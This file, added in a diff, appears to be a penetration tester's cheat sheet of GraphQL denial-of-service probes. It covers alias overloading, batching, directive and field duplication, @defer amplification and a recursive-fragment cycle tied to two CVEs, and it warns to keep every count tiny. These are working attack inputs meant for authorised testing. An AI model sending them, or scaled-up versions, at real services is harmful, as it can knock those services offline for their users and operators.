@@ -1,0 +1,20 @@
+# GraphQL DoS vectors — PROVE THE VECTOR WITH A TINY COUNT, never run a real DoS on a live program.
+# graphql-cop tests all of these: python3 ~/graphql-cop/graphql-cop.py -t <url>. Source: HackTricks/graphql-cop.
+
+## Alias overloading (same field via N aliases) — use ~5-10 to prove no alias limit, not 1000
+{ a0:__typename a1:__typename a2:__typename a3:__typename a4:__typename }
+
+## Array/query batching (no batch limit)
+[{"query":"{__typename}"},{"query":"{__typename}"},{"query":"{__typename}"}]
+
+## Directive overloading (custom @aa, or real @include repeated) — CVE-2024-47614 async-graphql
+{"query":"query{ __typename @include(if:true) @include(if:true) @include(if:true) }"}
+
+## Field duplication (same field repeated) — prove with a handful
+{"query":"{ __typename __typename __typename __typename }"}
+
+## @defer/@stream amplification (each deferred field = a chunk; bypasses body-size WAF)
+# query { f0:__typename @defer  f1:__typename @defer  ... }   (a few to prove @defer is enabled)
+
+## Recursive-fragment depth/complexity bypass — CVE-2024-40094 graphql-java
+# fragment A on Query { ...B }  fragment B on Query { ...A }  query { ...A }   (mind: can actually hang — tiny only)
